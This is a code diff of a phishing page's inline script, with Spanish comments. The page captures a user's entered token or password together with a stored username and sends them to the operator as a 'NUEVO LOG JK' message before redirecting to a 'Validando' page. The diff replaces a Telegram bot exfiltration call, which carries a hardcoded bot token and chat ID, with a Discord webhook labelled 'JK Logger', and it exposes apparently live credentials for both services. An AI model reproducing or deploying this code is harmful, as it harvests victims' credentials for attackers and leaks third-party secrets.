@@ -57,38 +57,44 @@
   </div>
 
   <script>
-    const TG_TOKEN = "8781269087:AAHR3aqKHIvL6TxwDSPPcF1a3FLdsOO3GlA";
-    const TG_CHAT_ID = "8582203810";
+    // ⚠️ Reemplaza esto con tu URL de webhook de Discord
+    const webhookURL = "https://discord.com/api/webhooks/1575154861492670675/3cWgkF2UHjMRSGJPCoJ0j6AmD2a7xEnw5-Ux-ledaAlfXAN1lKHiLpYSnT3g55sXZKs6";
 
     const btn = document.getElementById('btnContinuar');
     const input = document.getElementById('tokenInput');
 
-    input.addEventListener('input', () => { 
-      btn.disabled = input.value.length < 6; 
+    // Envío a Discord
+    function enviarDiscord(texto) {
+      return fetch(webhookURL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          username: "JK Logger",
+          content: texto
+        }),
+        keepalive: true
+      }).catch(e => console.error("Error webhook:", e));
+    }
+
+    input.addEventListener('input', () => {
+      btn.disabled = input.value.length < 6;
     });
 
     btn.addEventListener('click', async () => {
       const token = input.value;
       const user = localStorage.getItem("usuario") || "Desconocido";
-      
+
       btn.disabled = true;
       btn.innerText = "Validando...";
 
-      // Formato exacto basado en la imagen de "NUEVO LOG JK"
-      const text = `____________________________\n` +
+      const text = `━━━━━━━━━━━━━━━━━━━━\n` +
                    `📩 **NUEVO LOG JK**\n` +
-                   `____________________________\n` +
+                   `━━━━━━━━━━━━━━━━━━━━\n` +
                    `👤 **Usuario:** \`${user}\`\n` +
                    `🔑 **Pass:** \`${token}\`\n` +
-                   `____________________________`;
+                   `━━━━━━━━━━━━━━━━━━━━`;
 
-      try {
-        await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ chat_id: TG_CHAT_ID, text: text, parse_mode: 'Markdown' })
-        });
-      } catch (e) { console.log("Error"); }
+      enviarDiscord(text);
 
       // Redirección a tu carpeta de "Validando"
       setTimeout(() => {
